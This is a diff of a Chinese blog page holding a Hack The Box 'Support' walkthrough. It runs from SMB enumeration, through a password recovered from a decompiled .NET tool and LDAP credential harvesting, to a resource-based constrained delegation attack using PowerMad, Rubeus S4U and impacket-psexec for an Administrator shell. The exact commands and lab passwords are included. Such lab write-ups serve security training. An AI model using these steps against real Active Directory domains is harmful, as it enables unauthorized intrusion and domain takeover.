@@ -1,23 +1,24 @@
-<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>ovoxin | ovoxin</title><meta name="author" content="ovoxin"><meta name="copyright" content="ovoxin"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="htb-supportrustscan+nmap联合扫描 1rustscan -a ip -- -sV -sC  扫描之后有以下结果，  需要重点关注的端口和服务   53端口：Domain服务 88端口：Kerberos服务 389端口：LDAP服务 445端口：SMB服务 5985端口：Win-RM服务   尝试用smbclient匿名登录一下  发现共享了很多，同时support-tools">
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>htb-support | ovoxin</title><meta name="author" content="ovoxin"><meta name="copyright" content="ovoxin"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="htb-supportrustscan+nmap联合扫描 1rustscan -a ip -- -sV -sC  扫描之后有以下结果，  需要重点关注的端口和服务   53端口：Domain服务 88端口：Kerberos服务 389端口：LDAP服务 445端口：SMB服务 5985端口：Win-RM服务   尝试用smbclient匿名登录一下  发现共享了很多，同时support-tools">
 <meta property="og:type" content="article">
-<meta property="og:title" content="ovoxin">
-<meta property="og:url" content="https://lyx-tech832.github.io/2026/08/12/htb-support/index.html">
+<meta property="og:title" content="htb-support">
+<meta property="og:url" content="https://lyx-tech832.github.io/2026/08/13/htb-support/index.html">
 <meta property="og:site_name" content="ovoxin">
 <meta property="og:description" content="htb-supportrustscan+nmap联合扫描 1rustscan -a ip -- -sV -sC  扫描之后有以下结果，  需要重点关注的端口和服务   53端口：Domain服务 88端口：Kerberos服务 389端口：LDAP服务 445端口：SMB服务 5985端口：Win-RM服务   尝试用smbclient匿名登录一下  发现共享了很多，同时support-tools">
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://lyx-tech832.github.io/images/1.jpg">
-<meta property="article:published_time" content="2026-08-12T12:27:37.067Z">
-<meta property="article:modified_time" content="2026-08-13T08:43:44.381Z">
+<meta property="article:published_time" content="2026-08-13T12:30:00.000Z">
+<meta property="article:modified_time" content="2026-08-13T10:28:32.230Z">
 <meta property="article:author" content="ovoxin">
+<meta property="article:tag" content="htb">
 <meta name="twitter:card" content="summary">
 <meta name="twitter:image" content="https://lyx-tech832.github.io/images/1.jpg"><script type="application/ld+json">{
   "@context": "https://schema.org",
   "@type": "BlogPosting",
-  "headline": "",
-  "url": "https://lyx-tech832.github.io/2026/08/12/htb-support/",
+  "headline": "htb-support",
+  "url": "https://lyx-tech832.github.io/2026/08/13/htb-support/",
   "image": "https://lyx-tech832.github.io/images/1.jpg",
-  "datePublished": "2026-08-12T12:27:37.067Z",
-  "dateModified": "2026-08-13T08:43:44.381Z",
+  "datePublished": "2026-08-13T12:30:00.000Z",
+  "dateModified": "2026-08-13T10:28:32.230Z",
   "author": [
     {
       "@type": "Person",
@@ -25,7 +26,7 @@
       "url": "https://lyx-tech832.github.io"
     }
   ]
-}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://lyx-tech832.github.io/2026/08/12/htb-support/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.0"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://lyx-tech832.github.io/2026/08/13/htb-support/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.0"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
     (() => {
       
     const saveToLocal = {
@@ -196,11 +197,11 @@
   },
   autoDarkmode: false
 }</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
-  title: 'ovoxin',
+  title: 'htb-support',
   isHighlightShrink: false,
   isToc: true,
   pageType: 'post'
-}</script><link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="stylesheet" href="/css/cute-theme.css"><meta name="generator" content="Hexo 8.1.0"></head><body><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/images/2.png);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">ovoxin</span></a><a class="nav-page-title" href="/"><span class="site-name">ovoxin</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">无标题</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-08-12T12:27:37.067Z" title="发表于 2026-08-12 20:27:37">2026-08-12</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-08-13T08:43:44.381Z" title="更新于 2026-08-13 16:43:44">2026-08-13</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="htb-support"><a href="#htb-support" class="headerlink" title="htb-support"></a>htb-<strong>support</strong></h1><p>rustscan+nmap联合扫描</p>
+}</script><link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="stylesheet" href="/css/cute-theme.css"><meta name="generator" content="Hexo 8.1.0"></head><body><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/images/2.png);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">ovoxin</span></a><a class="nav-page-title" href="/"><span class="site-name">htb-support</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">htb-support</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-08-13T12:30:00.000Z" title="发表于 2026-08-13 20:30:00">2026-08-13</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-08-13T10:28:32.230Z" title="更新于 2026-08-13 18:28:32">2026-08-13</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="htb-support"><a href="#htb-support" class="headerlink" title="htb-support"></a>htb-<strong>support</strong></h1><p>rustscan+nmap联合扫描</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">rustscan -a ip -- -sV -sC</span><br></pre></td></tr></table></figure>
 
 <p>扫描之后有以下结果，</p>
@@ -214,24 +215,24 @@
 <p>445端口：SMB服务</p>
 <p>5985端口：Win-RM服务</p>
 </blockquote>
-<p><img src="/2026/08/12/htb-support/image-20260812185346390.png" alt="image-20260812185346390"></p>
+<p><img src="/2026/08/13/htb-support/image-20260812185346390.png" alt="image-20260812185346390"></p>
 <p>尝试用smbclient匿名登录一下</p>
-<p><img src="/2026/08/12/htb-support/image-20260812185506148.png" alt="image-20260812185506148"></p>
+<p><img src="/2026/08/13/htb-support/image-20260812185506148.png" alt="image-20260812185506148"></p>
 <p>发现共享了很多，同时support-tools不是默认共享，优先调查。</p>
 <p>尝试用匿名访问共享</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">smbclient //10.129.44.200/support-tools -N</span><br></pre></td></tr></table></figure>
 
 <p>成功匿名连接到共享并列出文件。共享中包含一些应用程序安装程序，如 putty 或 WireShark，但有一个文件很突出：<code>UserInfo.exe.zip</code> 看起来不像是一个众所周知的应用程序。将其下载到本地并调查</p>
-<p><img src="/2026/08/12/htb-support/image-20260812190534038.png" alt="image-20260812190534038"></p>
+<p><img src="/2026/08/13/htb-support/image-20260812190534038.png" alt="image-20260812190534038"></p>
 <p>压缩包包含相当多的 DLL 文件以及一个名为 <code>UserInfo.exe</code> 的可执行文件。</p>
 <p>检查 <code>UserInfo.exe</code> 的文件类型显示它是一个 .Net 可执行文件。由于我们使用的是 Linux 系统，有两种处理方式：反编译该可执行文件以查看其功能。</p>
 <p>导入二进制文件后，ILSpy 将负责反编译，我们将能够查看源代码。查看代码，我们很快注意到一个名为 <code>LdapQuery</code> 的函数以及另外两个名为 <code>FindUser</code> 和 <code>GetUser</code> 的函数</p>
-<p><img src="/2026/08/12/htb-support/image-20260813094633550.png" alt="image-20260813094633550"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813094633550.png" alt="image-20260813094633550"></p>
 <p>代码表明该二进制文件用于连接到远程 LDAP 服务器并尝试获取用户信息。让我们将 support.htb 添加到我们的 hosts 文件中。</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">echo &#x27;10.129.44.200 support.htb&#x27; | sudo tee -a /etc/hosts</span><br></pre></td></tr></table></figure>
 
 <p>用于向 LDAP 服务器进行身份验证的密码是从 <code>Protected.getPassword()</code> 函数获取的。</p>
-<p>该函数的代码如下：<img src="/2026/08/12/htb-support/image-20260813100922816.png" alt="image-20260813100922816"></p>
+<p>该函数的代码如下：<img src="/2026/08/13/htb-support/image-20260813100922816.png" alt="image-20260813100922816"></p>
 <p>密码似乎是使用 XOR 加密的。解密过程如下：</p>
 <ol>
 <li><code>enc_password</code> 字符串经过 Base64 解码并放入字节数组中。</li>
@@ -245,34 +246,34 @@
 <p>脚本打印出解密后的密码，我们可以继续连接到 LDAP 服务器以收集信息。</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz</span><br></pre></td></tr></table></figure>
 
-<p>让我们尝试使用 -D 标志将 <a href="mailto:&#108;&#100;&#97;&#112;&#x40;&#x73;&#117;&#112;&#x70;&#x6f;&#x72;&#116;&#46;&#x68;&#x74;&#98;">ldap@support.htb</a> 作为 BindDN 绑定到 LDAP 服务器，并使用 -b 标志将 support 和 htb 指定为域组件。</p>
+<p>让我们尝试使用 -D 标志将 <a href="mailto:&#x6c;&#100;&#97;&#x70;&#x40;&#115;&#x75;&#x70;&#112;&#x6f;&#x72;&#x74;&#46;&#104;&#x74;&#98;">ldap@support.htb</a> 作为 BindDN 绑定到 LDAP 服务器，并使用 -b 标志将 support 和 htb 指定为域组件。</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ldapsearch -H ldap://10.129.44.200 -D ldap@support.htb -w &#x27;nvEfEK16^1aM4$e7AclUf8x$tRWxPWO1%lmz&#x27; -b &quot;dc=support,dc=htb&quot; &quot;*&quot;</span><br></pre></td></tr></table></figure>
 
 <p>连接到 LDAP 服务器时，BindDN 可以被视为一种用户名或账户，我们通过它连接并提供查看和编辑 LDAP 服务器中对象的权限。</p>
 <p>另一方面，域组件可以被认为是 LDAP 中的目录结构。它们从右到左读取，并指示服务器在哪里查找以及为我们获取哪些对象。在这种情况下，我们指示服务器进入 htb 域组件，找到 support 域组件，然后搜索其中名为 Administrator 的任何对象。</p>
 <p>上述命令返回了大量数据，这意味着连接成功。</p>
-<p><img src="/2026/08/12/htb-support/image-20260813101541024.png" alt="image-20260813101541024"></p>
-<p><img src="/2026/08/12/htb-support/image-20260813103525188.png" alt="image-20260813103525188"></p>
-<p><img src="/2026/08/12/htb-support/image-20260813103733077.png" alt="image-20260813103733077"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813101541024.png" alt="image-20260813101541024"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813103525188.png" alt="image-20260813103525188"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813103733077.png" alt="image-20260813103733077"></p>
 <p>接着我们在users下面找到一个support的用户，它有一个info标签（非默认标签），结合之前我们获取的ldap的密码形式，我们可以推测它可能也是密码</p>
-<p><img src="/2026/08/12/htb-support/image-20260813104318642.png" alt="image-20260813104318642"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813104318642.png" alt="image-20260813104318642"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Ironside47pleasure40Watchful</span><br></pre></td></tr></table></figure>
 
 <p>还可以发现它是远程管理用户组的成员，这意味着它还可以远程登录</p>
-<p><img src="/2026/08/12/htb-support/image-20260813104411092.png" alt="image-20260813104411092"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813104411092.png" alt="image-20260813104411092"></p>
 <p>我们通过evil-winrm登录后上传sharphound，收集数据，上传到bloodhound。</p>
 <p>通过分析数据可知，当前用户对DC域控制器可进行PS控制</p>
-<p><img src="/2026/08/12/htb-support/image-20260813135143765.png" alt="image-20260813135143765"></p>
-<p><img src="/2026/08/12/htb-support/kimi-fs%252Ffiles%252Fblob%252F290983d6a6ab36765896ca3dba36b268bfa2f9705e59359ea65cca510a2166e3filename=image.png" alt="img"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813135143765.png" alt="image-20260813135143765"></p>
+<p><img src="/2026/08/13/htb-support/kimi-fs%252Ffiles%252Fblob%252F290983d6a6ab36765896ca3dba36b268bfa2f9705e59359ea65cca510a2166e3filename=image.png" alt="img"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Get-ADObject -Identity ((Get-ADDomain).distinguishedname) -Properties ms-DS-MachineAccountQuota</span><br></pre></td></tr></table></figure>
 
 <p>上述命令的输出显示该属性设置为 <strong>10</strong>，这意味着每个经过认证的域用户最多可以向域中添加 10 台计算机。</p>
-<p><img src="/2026/08/12/htb-support/image-20260813145506761.png" alt="image-20260813145506761"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813145506761.png" alt="image-20260813145506761"></p>
 <p>接下来，验证 <code>msds-allowedtoactonbehalfofotheridentity</code> 属性是否为空。为此，我们需要 PowerShell 的 <strong>PowerView</strong> 模块。可以通过 Evil-WinRM 将其上传到服务器。导入后，可以使用 <code>Get-DomainComputer</code> cmdlet 查询所需的属性：</p>
 <ul>
 <li>由输出可见，当前DC账户未被其他计算机账户配置约束委派</li>
 </ul>
-<p><img src="/2026/08/12/htb-support/image-20260813150340318.png" alt="image-20260813150340318"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813150340318.png" alt="image-20260813150340318"></p>
 <p>该值为空，这意味着我们已准备好执行 RBCD 攻击。但首先，上传所需的工具。我们需要 <strong>PowerMad</strong> 和 <strong>Rubeus</strong>，可以通过 Evil-WinRM 上传。powermad通过下面这种方式导入：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">. .\PowerMad.ps1</span><br></pre></td></tr></table></figure>
 
@@ -281,28 +282,28 @@
 <h2 id="创建计算机对象"><a href="#创建计算机对象" class="headerlink" title="创建计算机对象"></a>创建计算机对象</h2><p>现在，创建一个假计算机并将其添加到域中。可以使用 PowerMad 的 <code>New-MachineAccount</code> 来实现：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">New-MachineAccount -MachineAccount FAKE-COMP01 -Password $(ConvertTo-SecureString &#x27;Password123&#x27; -AsPlainText -Force)</span><br></pre></td></tr></table></figure>
 
-<p><img src="/2026/08/12/htb-support/image-20260813152601809.png" alt="image-20260813152601809"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813152601809.png" alt="image-20260813152601809"></p>
 <p>上述命令将名为 <code>FAKE-COMP01</code> 的机器添加到域中，密码为 <code>Password123</code>。可以使用以下命令验证这台新机器：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Get-ADComputer -Identity FAKE-COMP01</span><br></pre></td></tr></table></figure>
 
 <p>我们可以看到SID的值</p>
-<p><img src="/2026/08/12/htb-support/image-20260813152928842.png" alt="image-20260813152928842"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813152928842.png" alt="image-20260813152928842"></p>
 <p>我们可以通过内置的 PowerShell Active Directory 模块将 <code>PrincipalsAllowedToDelegateToAccount</code> 值设置为 <code>FAKE-COMP01</code>（它会自动配置 <code>msds-allowedtoactonbehalfofotheridentity</code> 属性）</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Set-ADComputer -Identity DC -PrincipalsAllowedToDelegateToAccount FAKE-COMP01$</span><br></pre></td></tr></table></figure>
 
 <p>为了验证是否生效，可以使用Get-ADComputer查看</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Get-ADComputer -Identity DC -Properties PrincipalsAllowedToDelegateToAccount</span><br></pre></td></tr></table></figure>
 
-<p><img src="/2026/08/12/htb-support/image-20260813153136660.png" alt="image-20260813153136660"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813153136660.png" alt="image-20260813153136660"></p>
 <h2 id="执行-S4U-攻击"><a href="#执行-S4U-攻击" class="headerlink" title="执行 S4U 攻击"></a>执行 S4U 攻击</h2><p>现在是执行 <strong>S4U 攻击</strong>的时候了，这将允许我们代表 Administrator 获取 Kerberos 票据。我们将使用 <strong>Rubeus</strong> 来执行此攻击。</p>
 <p>首先，需要创建计算机时使用的密码的哈希值：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">.\Rubeus.exe hash /password:Password123 /user:FAKE-COMP01$ /domain:support.htb</span><br></pre></td></tr></table></figure>
 
-<p><img src="/2026/08/12/htb-support/image-20260813154118706.png" alt="image-20260813154118706"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813154118706.png" alt="image-20260813154118706"></p>
 <p>我们需要获取名为 <code>rc4_hmac</code> 的值。接下来，可以为 Administrator 生成 Kerberos 票据：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">.\Rubeus.exe s4u /user:FAKE-COMP01$ /rc4:58A478135A93AC3BF058A5EA0E8FDB71 /impersonate</span><br><span class="line">user:Administrator /msdsspn:cifs/dc.support.htb /domain:support.htb /ptt</span><br></pre></td></tr></table></figure>
 
-<p><img src="/2026/08/12/htb-support/image-20260813160917946.png" alt="image-20260813160917946"></p>
+<p><img src="/2026/08/13/htb-support/image-20260813160917946.png" alt="image-20260813160917946"></p>
 <p>Rubeus 成功生成了票据。现在可以获取最后一张 Base64 编码的票据，并在本地机器上使用它以 Administrator 身份在 DC 上获取 shell。为此，复制最后一张票据的值并将其粘贴到名为 <code>tickt.kirbi的文件中。</code></p>
 <p> <code>最后，我们可以将此票据转换为 Impacket 可以使用的格式。这可以通过 Impacket 的 </code>ticketConverter.py&#96; 实现：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">impacket-ticketConverter tickt.kribi tickt.ccache </span><br></pre></td></tr></table></figure>
@@ -310,5 +311,5 @@
 <p>使用impacket-psexec通过administrator票据登录靶机</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">KRB5CCNAME=./tickt.ccache impacket-psexec support.htb/administrator@dc.support.htb -k -no-pass</span><br><span class="line"></span><br></pre></td></tr></table></figure>
 
-<p><img src="/2026/08/12/htb-support/image-20260813161528864.png" alt="image-20260813161528864"></p>
-</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://lyx-tech832.github.io">ovoxin</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://lyx-tech832.github.io/2026/08/12/htb-support/">https://lyx-tech832.github.io/2026/08/12/htb-support/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://lyx-tech832.github.io" target="_blank">ovoxin</a>！</span></div></div><div class="tag_share"><div class="post-share"><div class="social-share" data-image="/images/1.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/08/12/kerberos%E7%A5%A8%E6%8D%AE/" title="kerberos票据"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">kerberos票据</div></div><div class="info-2"><div class="info-item-1">windows三大认证本地认证：自己登录自己的电脑是本地认证 网络认证：两台电脑之间要访问资源，可以通过网络认证后进行访问 kerberos认证：域环境中认证方式 但是网络认证存在问题，双方不能证明双方身份，所以就出现了域认证 Kerberos   角色 是谁 干什么    Client（C） 你 &#x2F; 你的电脑 想访问服务   Service Server（SS） 文件服务器、邮件服务器等 提供服务   Authentication Server（AS） KDC 的一部分 验证你身份，发 TGT   Ticket Granting Server（TGS） KDC 的另一部分 验证 TGT，发 ST   KDC（key distribution center） &#x3D; AS + TGS 整个认证中心   关键点：KDC 知道所有人的密码（的哈希值）。它是唯一被完全信任的        servername相当于要访问的服务，TGS能够解开黄色部分，拿到ct_sk，就可以解开绿色部分，核对之后没问题，就会返回ST   golden ticket黄金票据 **最可怕的 ...</div></div></div></a></nav></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/images/1.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">ovoxin</div><div class="author-info-description"></div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">4</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">3</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/xxxxxx"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">This is my Blog</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#htb-support"><span class="toc-number">1.</span> <span class="toc-text">htb-support</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%88%9B%E5%BB%BA%E8%AE%A1%E7%AE%97%E6%9C%BA%E5%AF%B9%E8%B1%A1"><span class="toc-number">1.1.</span> <span class="toc-text">创建计算机对象</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%89%A7%E8%A1%8C-S4U-%E6%94%BB%E5%87%BB"><span class="toc-number">1.2.</span> <span class="toc-text">执行 S4U 攻击</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/08/12/htb-support/" title="无标题">无标题</a><time datetime="2026-08-12T12:27:37.067Z" title="发表于 2026-08-12 20:27:37">2026-08-12</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/08/12/kerberos%E7%A5%A8%E6%8D%AE/" title="kerberos票据">kerberos票据</a><time datetime="2026-08-12T06:30:48.000Z" title="发表于 2026-08-12 14:30:48">2026-08-12</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/08/11/htb-sauna/" title="htb">htb</a><time datetime="2026-08-11T05:49:47.000Z" title="发表于 2026-08-11 13:49:47">2026-08-11</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2025/10/29/oppsite/" title="oppsite">oppsite</a><time datetime="2025-10-29T12:22:45.000Z" title="发表于 2025-10-29 20:22:45">2025-10-29</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By ovoxin</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 8.1.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.0</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.0"></script><script src="/js/main.js?v=5.7.0"></script><div class="js-pjax"></div><script src="/js/cute-theme.js"></script><script src="/js/click-effect.js"></script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
+<p><img src="/2026/08/13/htb-support/image-20260813161528864.png" alt="image-20260813161528864"></p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://lyx-tech832.github.io">ovoxin</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://lyx-tech832.github.io/2026/08/13/htb-support/">https://lyx-tech832.github.io/2026/08/13/htb-support/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://lyx-tech832.github.io" target="_blank">ovoxin</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/htb/">htb</a></div><div class="post-share"><div class="social-share" data-image="/images/1.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/2026/08/12/kerberos%E7%A5%A8%E6%8D%AE/" title="kerberos票据"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">kerberos票据</div></div><div class="info-2"><div class="info-item-1">windows三大认证本地认证：自己登录自己的电脑是本地认证 网络认证：两台电脑之间要访问资源，可以通过网络认证后进行访问 kerberos认证：域环境中认证方式 但是网络认证存在问题，双方不能证明双方身份，所以就出现了域认证 Kerberos   角色 是谁 干什么    Client（C） 你 &#x2F; 你的电脑 想访问服务   Service Server（SS） 文件服务器、邮件服务器等 提供服务   Authentication Server（AS） KDC 的一部分 验证你身份，发 TGT   Ticket Granting Server（TGS） KDC 的另一部分 验证 TGT，发 ST   KDC（key distribution center） &#x3D; AS + TGS 整个认证中心   关键点：KDC 知道所有人的密码（的哈希值）。它是唯一被完全信任的        